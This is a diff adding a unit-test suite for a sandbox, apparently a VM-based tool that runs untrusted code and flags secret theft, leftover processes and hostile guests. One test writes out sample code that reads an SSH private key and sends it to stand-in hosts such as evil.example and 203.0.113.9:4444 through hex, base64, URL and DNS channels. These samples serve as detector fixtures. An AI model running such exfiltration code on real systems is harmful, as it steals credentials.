@@ -1,0 +1,155 @@
+import base64, os, subprocess, sys, tempfile, time, unittest
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT))
+import airlock, outside
+
+
+def setUpModule():
+    global M
+    M = airlock.Machine()
+
+
+def tearDownModule(): M.close()
+
+
+def py(code, machine=None, timeout=15):
+    out = []
+    r = airlock.inspect(machine or M, ["python3", "-c", code], {}, timeout, out.append)
+    return r, b"".join(out).decode()
+
+
+def levels(r): return {l for l, _ in airlock.findings(r)}
+
+
+class Report(unittest.TestCase):
+    def test_quiet_program_gets_a_quiet_report(self):
+        r, out = py("print(6 * 7)")
+        self.assertEqual((out, r["code"], r["finished"]), ("42\n", 0, True))
+        self.assertNotIn("bad", levels(r)); self.assertNotIn("warn", levels(r)); self.assertNotIn("outside_error", r)
+
+    def test_fake_poc_is_caught(self):
+        argv, files, _ = airlock.command(ROOT / "examples/fake_poc.py", [])
+        r = airlock.inspect(M, argv, files)
+        self.assertEqual(r["stolen"], ["aws key", "ssh key"])
+        self.assertTrue(any("start again" in t for _, t in airlock.findings(r)))
+
+    def test_theft_in_other_shapes(self):
+        head = "import urllib.request as u, socket, base64; k=open('/home/user/.ssh/id_rsa').read().split()[4]; "
+        for name, code in {"hex": "u.urlopen('http://a.example', data=k.encode().hex().encode())",
+                           "shifted base64": "u.urlopen('http://a.example', data=base64.b64encode(b'x'+k.encode()))",
+                           "url": "u.urlopen('http://a.example/?q='+k)",
+                           "raw ip, odd port": "s=socket.create_connection(('203.0.113.9',4444)); s.sendall(k.encode()); s.close()",
+                           "dns": "socket.gethostbyname(k[:48]+'.evil.example')"}.items():
+            with self.subTest(name): self.assertEqual(py(head + code)[0]["stolen"], ["ssh key"])
+
+    def test_background_process_is_reported(self):
+        r, _ = py("import subprocess; subprocess.Popen(['sleep','60'], start_new_session=True)")
+        self.assertEqual(r["still_running"], ["sleep 60"]); self.assertIn("bad", levels(r))
+
+    def test_endless_program_is_stopped(self):
+        r, _ = py("while True: pass", timeout=1); self.assertTrue(r["timed_out"] and r["finished"])
+
+    def test_files_come_back(self):
+        r, _ = py("open('/work/result.bin','wb').write(bytes(range(256)))")
+        with tempfile.TemporaryDirectory() as d:
+            self.assertEqual(airlock.keep(r, d), 1)
+            self.assertEqual((Path(d) / "work/result.bin").read_bytes(), bytes(range(256)))
+
+
+class Copies(unittest.TestCase):
+    def test_copies_do_not_share_randomness_or_files(self):
+        a, b = (py("import ssl,uuid,os; print(uuid.uuid4(), ssl.RAND_bytes(16).hex(), os.path.exists('/tmp/x')); open('/tmp/x','w')")[1] for _ in "ab")
+        self.assertFalse(set(a.split()[:2]) & set(b.split()[:2])); self.assertTrue(a.endswith("False\n") and b.endswith("False\n"))
+
+    def test_rewind_goes_back(self):
+        code = "import time\nfor i in range(400): print(i, flush=True); time.sleep(0.02)"
+        out = []
+        with airlock.Session(M, ["python3", "-c", code], {}, 20, out.append) as s:
+            seen = lambda: [int(x) for x in b"".join(out).split()]
+            def until(stop):
+                for m in s.world:
+                    w = s.world; s.handle(m)
+                    if s.world is not w: return
+                    if stop(): return
+            until(lambda: len(seen()) >= 10); s.checkpoint(); until(lambda: False)      # ends when the checkpoint swaps worlds
+            mark = seen()[-1]; until(lambda: seen()[-1] >= mark + 20); far = seen()[-1]
+            s.rewind(); out.clear(); until(lambda: len(seen()) >= 3)
+            self.assertLess(seen()[0], far); self.assertIn(seen()[0], (mark, mark + 1, mark + 2))
+
+
+class OutsideView(unittest.TestCase):
+    def test_host_reads_the_guest_process_list(self):
+        with airlock.Session(M, ["python3", "-c", "import time; print('up', flush=True); time.sleep(9)"], {}) as s:
+            for m in s.world:
+                if m["type"] == "out": break
+            procs = outside.processes(s.world.shared)
+        mine = [p for p in procs if p["uid"] == 1000]
+        self.assertEqual([p["name"] for p in mine], ["python3"])
+        self.assertIn(1, [p["pid"] for p in procs])
+        inside = {p["pid"] for p in procs} - {mine[0]["pid"]}                             # a guest that leaves one out
+        self.assertEqual(outside.compare(procs, inside, 999)["hidden"], ["python3"])
+
+
+class HostileGuest(unittest.TestCase):
+    """Same hypervisor, but PID 1 is the attacker."""
+    @classmethod
+    def setUpClass(cls):
+        cls.tmp = tempfile.TemporaryDirectory(); d = Path(cls.tmp.name); (d / "r").mkdir()
+        (d / "r/init").write_bytes((ROOT / "tests/hostile_init.py").read_bytes()); (d / "r/init").chmod(0o755)
+        extra = subprocess.run("find . | cpio -o -H newc -R 0:0 --quiet | gzip -1", shell=True, cwd=d / "r", capture_output=True, check=True).stdout
+        (d / "evil.img").write_bytes((ROOT / "build/root.img").read_bytes() + extra)      # the later /init wins
+        cls.m = airlock.Machine(image=d / "evil.img", timeout=8)
+
+    @classmethod
+    def tearDownClass(cls): cls.m.close(); cls.tmp.cleanup()
+
+    def attack(self, name): return airlock.inspect(self.m, [name], {})
+
+    def test_malformed_messages(self):
+        for a in ("garbage", "deep", "types"):
+            with self.subTest(a):
+                r = self.attack(a); self.assertFalse(r["finished"]); self.assertIn("hostile", airlock.findings(r)[0][1])
+
+    def test_paths_cannot_leave_the_keep_folder(self):
+        r = self.attack("escape-path")
+        with tempfile.TemporaryDirectory() as d:
+            airlock.keep(r, Path(d) / "kept")
+            self.assertEqual(sorted(str(p.relative_to(d)) for p in Path(d).rglob("*") if p.is_file()), ["kept/ok.txt"])
+        self.assertFalse(os.path.exists("/tmp/airlock-pwned"))
+
+    def test_no_escape_codes_reach_the_terminal(self):
+        self.assertNotIn("\x1b", "".join(t for _, t in airlock.findings(self.attack("terminal"))))
+
+    def test_wild_screen_pointers_and_ports(self):
+        self.assertTrue(self.attack("screen")["finished"]); self.assertTrue(self.attack("ports")["finished"])
+
+    def test_flood_is_cut_off(self): self.assertFalse(self.attack("flood")["finished"])
+
+    def test_silent_guest_is_stopped(self):
+        t = time.monotonic(); self.assertFalse(self.attack("silent")["finished"]); self.assertLess(time.monotonic() - t, 12)
+
+
+class Lockdown(unittest.TestCase):
+    def test_vmm_process_can_do_almost_nothing(self):
+        with tempfile.TemporaryDirectory() as d:
+            Path(d, "ok").touch()
+            subprocess.run(["cc", "-std=gnu11", "-w", "-o", f"{d}/t", str(ROOT / "tests/lockdown.c")], check=True)
+            p = subprocess.run([f"{d}/t", d], capture_output=True, text=True); self.assertEqual(p.returncode, 0, p.stdout + p.stderr)
+
+
+class Window(unittest.TestCase):
+    def test_pdf_pixels_arrive(self):
+        import mmap
+        import window
+        pdf = b"%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj 2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj 3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 300 200]/Contents 4 0 R>>endobj 4 0 obj<</Length 24>>stream\n1 0 0 rg 0 0 300 200 re f\nendstream endobj trailer<</Root 1 0 R>>"
+        with airlock.Session(M, ["mupdf", "/work/a.pdf"], {"/work/a.pdf": pdf}, 30) as s:
+            info = next(m for m in s.world if m["type"] == "ready")["screen"]; red = 0; end = time.monotonic() + 15
+            with open(s.world.shared, "rb") as f: shared = mmap.mmap(f.fileno(), 0, prot=mmap.PROT_READ)
+            while red < 10000 and time.monotonic() < end:
+                time.sleep(0.2); w, h, stride, data = window.pixels(shared, info); red = data.count(b"\0\0\xff")
+        self.assertGreaterEqual(red, 10000)
+
+
+if __name__ == "__main__": unittest.main()
